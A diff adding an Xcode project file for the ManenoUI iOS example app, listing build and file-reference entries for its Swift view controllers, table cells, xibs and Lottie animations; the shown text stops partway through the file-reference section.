@@ -1,0 +1,1128 @@
+// !$*UTF8*$!
+{
+	archiveVersion = 1;
+	classes = {
+	};
+	objectVersion = 55;
+	objects = {
+
+/* Begin PBXBuildFile section */
+		18E0747527DCCE81004D5CE1 /* DragonShopItemsVc.swift in Sources */ = {isa = PBXBuildFile; fileRef = 18E0747427DCCE81004D5CE1 /* DragonShopItemsVc.swift */; };
+		364DD23929B892B900E7C3C3 /* BookCollectionVC4.swift in Sources */ = {isa = PBXBuildFile; fileRef = 364DD23829B892B900E7C3C3 /* BookCollectionVC4.swift */; };
+		36ED427629B8CEBA00AD1A4F /* LibraryDetailsCollectionViewTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 36ED427529B8CEBA00AD1A4F /* LibraryDetailsCollectionViewTableViewModel.swift */; };
+		5B0A0CB9294087440028C617 /* CategoryCollectionViewCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5B0A0CB7294087440028C617 /* CategoryCollectionViewCell.swift */; };
+		5B0A0CBA294087440028C617 /* CategoryCollectionViewCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 5B0A0CB8294087440028C617 /* CategoryCollectionViewCell.xib */; };
+		5B0A0CBE29408F050028C617 /* CategoriesVc.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5B0A0CBD29408F050028C617 /* CategoriesVc.swift */; };
+		5B55F50226AEBE6E0069264A /* TextFieldsViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5B55F50126AEBE6E0069264A /* TextFieldsViewModel.swift */; };
+		5B55F50A26AED1940069264A /* TextFieldTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5B55F50826AED1940069264A /* TextFieldTableCell.swift */; };
+		5B55F50B26AED1940069264A /* TextFieldTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 5B55F50926AED1940069264A /* TextFieldTableCell.xib */; };
+		5B7F145126CBEFE9004716C9 /* DragonItemsVc.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5B7F145026CBEFE9004716C9 /* DragonItemsVc.swift */; };
+		5B7F145326CC096E004716C9 /* OtherElementsViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5B7F145226CC096E004716C9 /* OtherElementsViewModel.swift */; };
+		5B7F145526CC0E22004716C9 /* DragonItemsViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5B7F145426CC0E22004716C9 /* DragonItemsViewModel.swift */; };
+		5BD5392629D6FA2D00CD9C56 /* LibraryWithHeader.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5BD5392529D6FA2D00CD9C56 /* LibraryWithHeader.swift */; };
+		5BEDDE39271F061400890304 /* ProgressVc.swift in Sources */ = {isa = PBXBuildFile; fileRef = 5BEDDE38271F061400890304 /* ProgressVc.swift */; };
+		607FACD61AFB9204008FA782 /* AppDelegate.swift in Sources */ = {isa = PBXBuildFile; fileRef = 607FACD51AFB9204008FA782 /* AppDelegate.swift */; };
+		607FACD81AFB9204008FA782 /* ViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 607FACD71AFB9204008FA782 /* ViewController.swift */; };
+		607FACDB1AFB9204008FA782 /* Main.storyboard in Resources */ = {isa = PBXBuildFile; fileRef = 607FACD91AFB9204008FA782 /* Main.storyboard */; };
+		607FACDD1AFB9204008FA782 /* Images.xcassets in Resources */ = {isa = PBXBuildFile; fileRef = 607FACDC1AFB9204008FA782 /* Images.xcassets */; };
+		607FACE01AFB9204008FA782 /* LaunchScreen.xib in Resources */ = {isa = PBXBuildFile; fileRef = 607FACDE1AFB9204008FA782 /* LaunchScreen.xib */; };
+		8368003053B26AD8E5F295FD /* Pods_ManenoUI_Example.framework in Frameworks */ = {isa = PBXBuildFile; fileRef = 9595E2944914E0299B8EDF32 /* Pods_ManenoUI_Example.framework */; };
+		8AC991A528AB80D20089F79A /* DragonSelectionVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = 8AC991A428AB80D20089F79A /* DragonSelectionVC.swift */; };
+		9A029D962503CE2000DBE3D0 /* FakeCellData.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A029D952503CE2000DBE3D0 /* FakeCellData.swift */; };
+		9A029D982503CE8900DBE3D0 /* BookCollectionVC2.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A029D972503CE8900DBE3D0 /* BookCollectionVC2.swift */; };
+		9A06181D26D661B600E1B384 /* PopupListViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A06181C26D661B600E1B384 /* PopupListViewModel.swift */; };
+		9A1655D1264ADF3100819858 /* BookCollectionVC3.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A1655D0264ADF3100819858 /* BookCollectionVC3.swift */; };
+		9A176BEE26ABFADD009E6DA1 /* Dragon.json in Resources */ = {isa = PBXBuildFile; fileRef = 9A176BE926ABFADD009E6DA1 /* Dragon.json */; };
+		9A176BEF26ABFADD009E6DA1 /* Bell.json in Resources */ = {isa = PBXBuildFile; fileRef = 9A176BEA26ABFADD009E6DA1 /* Bell.json */; };
+		9A176BF026ABFADD009E6DA1 /* Buddy.json in Resources */ = {isa = PBXBuildFile; fileRef = 9A176BEB26ABFADD009E6DA1 /* Buddy.json */; };
+		9A176BF126ABFADD009E6DA1 /* Play_button.json in Resources */ = {isa = PBXBuildFile; fileRef = 9A176BEC26ABFADD009E6DA1 /* Play_button.json */; };
+		9A176BF226ABFADD009E6DA1 /* Book.json in Resources */ = {isa = PBXBuildFile; fileRef = 9A176BED26ABFADD009E6DA1 /* Book.json */; };
+		9A176BFB26AC4BCB009E6DA1 /* LottieAnimationView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A176BFA26AC4BCB009E6DA1 /* LottieAnimationView.swift */; };
+		9A239B4B24D446640036D625 /* BookTableVC1.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A239B4A24D446640036D625 /* BookTableVC1.swift */; };
+		9A30B15024A5D5220037BE8C /* TableVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A30B14F24A5D5220037BE8C /* TableVC.swift */; };
+		9A30B15224A5D6430037BE8C /* TableProtocols.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A30B15124A5D6430037BE8C /* TableProtocols.swift */; };
+		9A30B15524A5D74D0037BE8C /* HomeTableVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A30B15424A5D74D0037BE8C /* HomeTableVM.swift */; };
+		9A30B15724A5D8410037BE8C /* TextTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A30B15624A5D8410037BE8C /* TextTableCell.swift */; };
+		9A30B15924A5D8FD0037BE8C /* TextTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A30B15824A5D8FD0037BE8C /* TextTableCell.xib */; };
+		9A45B42427DCA20200A6C54D /* PhoneTextFieldTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A45B42327DCA20200A6C54D /* PhoneTextFieldTableCell.swift */; };
+		9A45B42827DCA5C300A6C54D /* PhoneTextFieldTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A45B42727DCA5C300A6C54D /* PhoneTextFieldTableCell.xib */; };
+		9A475232266A382D00F16A3E /* ButtonTableCellVM2.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A475231266A382D00F16A3E /* ButtonTableCellVM2.swift */; };
+		9A475239266A390000F16A3E /* ButtonTableCell2.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A475238266A390000F16A3E /* ButtonTableCell2.xib */; };
+		9A4CB2BF266A92C200E25DA5 /* ImagesTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A4CB2BE266A92C200E25DA5 /* ImagesTableViewModel.swift */; };
+		9A4CB2C2266A937B00E25DA5 /* ImageTableCellVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A4CB2C1266A937B00E25DA5 /* ImageTableCellVM.swift */; };
+		9A4CB2C8266A946200E25DA5 /* ImageTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A4CB2C7266A946200E25DA5 /* ImageTableCell.xib */; };
+		9A5AA0FC24BA1508004B8E82 /* SliderTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A5AA0FB24BA1508004B8E82 /* SliderTableCell.swift */; };
+		9A5AA0FE24BA1562004B8E82 /* SliderTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A5AA0FD24BA1562004B8E82 /* SliderTableCell.xib */; };
+		9A5AA10024BA1952004B8E82 /* ControlsTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A5AA0FF24BA1952004B8E82 /* ControlsTableViewModel.swift */; };
+		9A5AA10324BA1CD7004B8E82 /* ProgressTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A5AA10224BA1CD7004B8E82 /* ProgressTableCell.swift */; };
+		9A5AA10724BA2036004B8E82 /* ProgressTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A5AA10424BA1D0C004B8E82 /* ProgressTableCell.xib */; };
+		9A5B017A265B6996001B7B4E /* ColorsTableViewModel2.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A5B0179265B6996001B7B4E /* ColorsTableViewModel2.swift */; };
+		9A5B0180265B945A001B7B4E /* TypographyTableViewModel2.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A5B017C265B92FC001B7B4E /* TypographyTableViewModel2.swift */; };
+		9A7B209226B1889100C31528 /* SettingsTabBarController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A7B209126B1889100C31528 /* SettingsTabBarController.swift */; };
+		9A8DACA524C0812F006C10D0 /* LabelTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A8DACA424C0812F006C10D0 /* LabelTableCell.swift */; };
+		9A8DACA724C081CE006C10D0 /* LabelTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A8DACA624C081CE006C10D0 /* LabelTableCell.xib */; };
+		9A8F8384265E3F1C00E94F43 /* ButtonsTableViewModel2.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A8F8383265E3F1C00E94F43 /* ButtonsTableViewModel2.swift */; };
+		9A9068E924B1ACF200458D76 /* TypographyTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A9068E824B1ACF200458D76 /* TypographyTableViewModel.swift */; };
+		9A9068EC24B1AF7400458D76 /* TypographyTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A9068EB24B1AF7400458D76 /* TypographyTableCell.swift */; };
+		9A9068EE24B1B03400458D76 /* TypographyTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9A9068ED24B1B03400458D76 /* TypographyTableCell.xib */; };
+		9A9264F226A039F600F28A6D /* NarrationUserListVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A9264F126A039F600F28A6D /* NarrationUserListVC.swift */; };
+		9A98680927BF89EC002A8433 /* QuizViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A98680827BF89EC002A8433 /* QuizViewController.swift */; };
+		9A98680B27BF8BE5002A8433 /* QuizViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A98680A27BF8BE5002A8433 /* QuizViewModel.swift */; };
+		9A98681827C0E8B6002A8433 /* CountDownTimer.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A98681727C0E8B6002A8433 /* CountDownTimer.swift */; };
+		9A9D747124CC694000A41268 /* BookCollectionVC1.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A9D747024CC694000A41268 /* BookCollectionVC1.swift */; };
+		9A9D747424CC7C4D00A41268 /* CollectionViewAnimationTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9A9D747324CC7C4D00A41268 /* CollectionViewAnimationTableViewModel.swift */; };
+		9AAB95B02670BAC50043F4BF /* CategoryTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AAB95AF2670BAC50043F4BF /* CategoryTableViewModel.swift */; };
+		9AAB95B42670BB3B0043F4BF /* CategoryTableCellVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AAB95B32670BB3B0043F4BF /* CategoryTableCellVM.swift */; };
+		9AAB95BC2670C0C30043F4BF /* TableNodeVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AAB95BB2670C0C30043F4BF /* TableNodeVC.swift */; };
+		9AAB961226733A0F0043F4BF /* SegmentTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AAB961126733A0F0043F4BF /* SegmentTableCell.swift */; };
+		9AAB961526733AE50043F4BF /* SegmentTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9AAB961426733AE50043F4BF /* SegmentTableCell.xib */; };
+		9AAB961A26733F9E0043F4BF /* SegmentTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AAB961926733F9E0043F4BF /* SegmentTableViewModel.swift */; };
+		9AC12FD824AE2DBA00FFC8B4 /* ColorTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AC12FD724AE2DBA00FFC8B4 /* ColorTableCell.swift */; };
+		9AC12FDA24AE2DC500FFC8B4 /* ColorTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9AC12FD924AE2DC500FFC8B4 /* ColorTableCell.xib */; };
+		9AC12FE224AE33AF00FFC8B4 /* ColorsTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AC12FE124AE33AF00FFC8B4 /* ColorsTableViewModel.swift */; };
+		9ACAD707250CE688000068B4 /* BookTableVC2.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ACAD706250CE688000068B4 /* BookTableVC2.swift */; };
+		9ACC986524A5E8CE00FC5C50 /* ButtonsTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ACC986424A5E8CE00FC5C50 /* ButtonsTableViewModel.swift */; };
+		9ACC986724A5E9E700FC5C50 /* ButtonTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ACC986624A5E9E700FC5C50 /* ButtonTableCell.swift */; };
+		9ACC986A24A5EBEF00FC5C50 /* ButtonTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9ACC986924A5EBEF00FC5C50 /* ButtonTableCell.xib */; };
+		9ACC986C24A62F0F00FC5C50 /* UIView+Extensions.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ACC986B24A62F0F00FC5C50 /* UIView+Extensions.swift */; };
+		9ADD1F98267B682200371A6D /* TabBarViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ADD1F97267B682200371A6D /* TabBarViewController.swift */; };
+		9ADD7B962678C68A009851AE /* ViewTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ADD7B952678C68A009851AE /* ViewTableCell.swift */; };
+		9ADD7B982678C720009851AE /* ViewTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9ADD7B972678C720009851AE /* ViewTableCell.xib */; };
+		9ADD7B9C2678CE89009851AE /* TabBarViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ADD7B9B2678CE89009851AE /* TabBarViewModel.swift */; };
+		9ADD7B9E2678CFDC009851AE /* TabBarVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ADD7B9D2678CFDC009851AE /* TabBarVC.swift */; };
+		9ADDEF722675FE7400CC095A /* FilterButtonCellVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9ADDEF712675FE7400CC095A /* FilterButtonCellVM.swift */; };
+		9AF505B326942BF200F77F0A /* ReadingTableViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AF505B226942BF200F77F0A /* ReadingTableViewModel.swift */; };
+		9AF505B52694306700F77F0A /* ReadingTableCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AF505B42694306700F77F0A /* ReadingTableCell.swift */; };
+		9AF505B72694306D00F77F0A /* ReadingTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9AF505B62694306D00F77F0A /* ReadingTableCell.xib */; };
+		9AF600F1276F467300A6C657 /* QuizListViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AF600F0276F467300A6C657 /* QuizListViewModel.swift */; };
+		9AF600F4276F46C100A6C657 /* QuizTableCellVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AF600F3276F46C100A6C657 /* QuizTableCellVM.swift */; };
+		9AF600F8276F485A00A6C657 /* QuizTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9AF600F7276F485A00A6C657 /* QuizTableCell.xib */; };
+		9AF600FD276F5A7B00A6C657 /* SigninControlsListViewModel.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AF600FC276F5A7B00A6C657 /* SigninControlsListViewModel.swift */; };
+		9AF600FF276F5AD200A6C657 /* SigninControlsTableCellVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AF600FE276F5AD200A6C657 /* SigninControlsTableCellVM.swift */; };
+		9AF60103276F5C6D00A6C657 /* SigninControlsTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9AF60102276F5C6D00A6C657 /* SigninControlsTableCell.xib */; };
+		9AFB167A2774B65D00DDD786 /* CreateCustomPlanVC.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AFB16792774B65D00DDD786 /* CreateCustomPlanVC.swift */; };
+		9AFB167D2774B73200DDD786 /* CustomPlanCellVM.swift in Sources */ = {isa = PBXBuildFile; fileRef = 9AFB167C2774B73200DDD786 /* CustomPlanCellVM.swift */; };
+		9AFB167F2774B73A00DDD786 /* CustomPlanCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 9AFB167E2774B73A00DDD786 /* CustomPlanCell.xib */; };
+/* End PBXBuildFile section */
+
+/* Begin PBXCopyFilesBuildPhase section */
+		9AA85D7D2678E3AB001F956F /* Embed Frameworks */ = {
+			isa = PBXCopyFilesBuildPhase;
+			buildActionMask = 2147483647;
+			dstPath = "";
+			dstSubfolderSpec = 10;
+			files = (
+			);
+			name = "Embed Frameworks";
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXCopyFilesBuildPhase section */
+
+/* Begin PBXFileReference section */
+		06268F4EBA5D2143D2DFB736 /* Pods-ManenoUI_Example.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-ManenoUI_Example.release.xcconfig"; path = "Target Support Files/Pods-ManenoUI_Example/Pods-ManenoUI_Example.release.xcconfig"; sourceTree = "<group>"; };
+		18E0747427DCCE81004D5CE1 /* DragonShopItemsVc.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = DragonShopItemsVc.swift; sourceTree = "<group>"; };
+		3176323D2C7451ED3C5A92B1 /* Pods-ManenoUI_Tests.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-ManenoUI_Tests.debug.xcconfig"; path = "Target Support Files/Pods-ManenoUI_Tests/Pods-ManenoUI_Tests.debug.xcconfig"; sourceTree = "<group>"; };
+		364DD23829B892B900E7C3C3 /* BookCollectionVC4.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = BookCollectionVC4.swift; sourceTree = "<group>"; };
+		36ED427529B8CEBA00AD1A4F /* LibraryDetailsCollectionViewTableViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = LibraryDetailsCollectionViewTableViewModel.swift; sourceTree = "<group>"; };
+		48A1694F3113B312D838FE50 /* LICENSE */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text; name = LICENSE; path = ../LICENSE; sourceTree = "<group>"; };
+		5B0A0CB7294087440028C617 /* CategoryCollectionViewCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CategoryCollectionViewCell.swift; sourceTree = "<group>"; };
+		5B0A0CB8294087440028C617 /* CategoryCollectionViewCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = CategoryCollectionViewCell.xib; sourceTree = "<group>"; };
+		5B0A0CBD29408F050028C617 /* CategoriesVc.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CategoriesVc.swift; sourceTree = "<group>"; };
+		5B55F50126AEBE6E0069264A /* TextFieldsViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TextFieldsViewModel.swift; sourceTree = "<group>"; };
+		5B55F50826AED1940069264A /* TextFieldTableCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TextFieldTableCell.swift; sourceTree = "<group>"; };
+		5B55F50926AED1940069264A /* TextFieldTableCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = TextFieldTableCell.xib; sourceTree = "<group>"; };
+		5B7F145026CBEFE9004716C9 /* DragonItemsVc.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = DragonItemsVc.swift; sourceTree = "<group>"; };
+		5B7F145226CC096E004716C9 /* OtherElementsViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = OtherElementsViewModel.swift; sourceTree = "<group>"; };
+		5B7F145426CC0E22004716C9 /* DragonItemsViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = DragonItemsViewModel.swift; sourceTree = "<group>"; };
+		5BD5392529D6FA2D00CD9C56 /* LibraryWithHeader.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = LibraryWithHeader.swift; sourceTree = "<group>"; };
+		5BEDDE38271F061400890304 /* ProgressVc.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ProgressVc.swift; sourceTree = "<group>"; };
+		607FACD01AFB9204008FA782 /* ManenoUI_Example.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = ManenoUI_Example.app; sourceTree = BUILT_PRODUCTS_DIR; };
+		607FACD41AFB9204008FA782 /* Info.plist */ = {isa = PBXFileReference; lastKnownFileType = text.plist.xml; path = Info.plist; sourceTree = "<group>"; };
+		607FACD51AFB9204008FA782 /* AppDelegate.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AppDelegate.swift; sourceTree = "<group>"; };
+		607FACD71AFB9204008FA782 /* ViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ViewController.swift; sourceTree = "<group>"; };
+		607FACDA1AFB9204008FA782 /* Base */ = {isa = PBXFileReference; lastKnownFileType = file.storyboard; name = Base; path = Base.lproj/Main.storyboard; sourceTree = "<group>"; };
+		607FACDC1AFB9204008FA782 /* Images.xcassets */ = {isa = PBXFileReference; lastKnownFileType = folder.assetcatalog; path = Images.xcassets; sourceTree = "<group>"; };
+		607FACDF1AFB9204008FA782 /* Base */ = {isa = PBXFileReference; lastKnownFileType = file.xib; name = Base; path = Base.lproj/LaunchScreen.xib; sourceTree = "<group>"; };
+		78C06D9DBE90F9023509D830 /* Pods-ManenoUI_Example.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-ManenoUI_Example.debug.xcconfig"; path = "Target Support Files/Pods-ManenoUI_Example/Pods-ManenoUI_Example.debug.xcconfig"; sourceTree = "<group>"; };
+		8AC991A428AB80D20089F79A /* DragonSelectionVC.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = DragonSelectionVC.swift; sourceTree = "<group>"; };
+		9595E2944914E0299B8EDF32 /* Pods_ManenoUI_Example.framework */ = {isa = PBXFileReference; explicitFileType = wrapper.framework; includeInIndex = 0; path = Pods_ManenoUI_Example.framework; sourceTree = BUILT_PRODUCTS_DIR; };
+		9A029D952503CE2000DBE3D0 /* FakeCellData.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = FakeCellData.swift; sourceTree = "<group>"; };
+		9A029D972503CE8900DBE3D0 /* BookCollectionVC2.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = BookCollectionVC2.swift; sourceTree = "<group>"; };
+		9A06181C26D661B600E1B384 /* PopupListViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = PopupListViewModel.swift; sourceTree = "<group>"; };
+		9A1655D0264ADF3100819858 /* BookCollectionVC3.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = BookCollectionVC3.swift; sourceTree = "<group>"; };
+		9A176BE926ABFADD009E6DA1 /* Dragon.json */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.json; path = Dragon.json; sourceTree = "<group>"; };
+		9A176BEA26ABFADD009E6DA1 /* Bell.json */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.json; path = Bell.json; sourceTree = "<group>"; };
+		9A176BEB26ABFADD009E6DA1 /* Buddy.json */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.json; path = Buddy.json; sourceTree = "<group>"; };
+		9A176BEC26ABFADD009E6DA1 /* Play_button.json */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.json; path = Play_button.json; sourceTree = "<group>"; };
+		9A176BED26ABFADD009E6DA1 /* Book.json */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = text.json; path = Book.json; sourceTree = "<group>"; };
+		9A176BFA26AC4BCB009E6DA1 /* LottieAnimationView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = LottieAnimationView.swift; sourceTree = "<group>"; };
+		9A239B4A24D446640036D625 /* BookTableVC1.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = BookTableVC1.swift; sourceTree = "<group>"; };
+		9A30B14F24A5D5220037BE8C /* TableVC.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TableVC.swift; sourceTree = "<group>"; };
+		9A30B15124A5D6430037BE8C /* TableProtocols.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TableProtocols.swift; sourceTree = "<group>"; };
+		9A30B15424A5D74D0037BE8C /* HomeTableVM.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HomeTableVM.swift; sourceTree = "<group>"; };
+		9A30B15624A5D8410037BE8C /* TextTableCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TextTableCell.swift; sourceTree = "<group>"; };
+		9A30B15824A5D8FD0037BE8C /* TextTableCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = TextTableCell.xib; sourceTree = "<group>"; };
+		9A45B42327DCA20200A6C54D /* PhoneTextFieldTableCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = PhoneTextFieldTableCell.swift; sourceTree = "<group>"; };
+		9A45B42727DCA5C300A6C54D /* PhoneTextFieldTableCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = PhoneTextFieldTableCell.xib; sourceTree = "<group>"; };
+		9A475231266A382D00F16A3E /* ButtonTableCellVM2.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ButtonTableCellVM2.swift; sourceTree = "<group>"; };
+		9A475238266A390000F16A3E /* ButtonTableCell2.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = ButtonTableCell2.xib; sourceTree = "<group>"; };
+		9A4CB2BE266A92C200E25DA5 /* ImagesTableViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ImagesTableViewModel.swift; sourceTree = "<group>"; };
+		9A4CB2C1266A937B00E25DA5 /* ImageTableCellVM.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ImageTableCellVM.swift; sourceTree = "<group>"; };
+		9A4CB2C7266A946200E25DA5 /* ImageTableCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = ImageTableCell.xib; sourceTree = "<group>"; };
+		9A5AA0FB24BA1508004B8E82 /* SliderTableCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = SliderTableCell.swift; sourceTree = "<group>"; };
+		9A5AA0FD24BA1562004B8E82 /* SliderTableCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = SliderTableCell.xib; sourceTree = "<group>"; };
+		9A5AA0FF24BA1952004B8E82 /* ControlsTableViewModel.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ControlsTableViewModel.swift; sourceTree = "<group>"; };
+		9A5AA10224BA1CD7004B8E82 /* ProgressTableCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ProgressTableCell.swift; sourceTree = "<group>"; };
+		9A5AA10424BA1D0C004B8E82 /* ProgressTableCell.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = ProgressTableCell.xib; sourceTree = "<group>"; };
+		9A5B0179265B6996001B7B4E /* ColorsTableViewModel2.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ColorsTableViewModel2.swift; sourceTree = "<group>"; };
+		9A5B017C265B92FC001B7B4E /* TypographyTableViewModel2.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TypographyTableViewModel2.swift; sourceTree = "<group>"; };
+		9A7B209126B1889100C31528 /* SettingsTabBarController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = SettingsTabBarController.swift; sourceTree = "<group>"; };
+		9A8DACA424C0812F006C10D0 /* LabelTableCell.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = LabelTableCell.swift; sourceTree = "<group>"; };
+		9A8DACA624C081CE006C10D0 /* LabelTableCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = LabelTableCell.xib; sourceTree = "<group>"; };
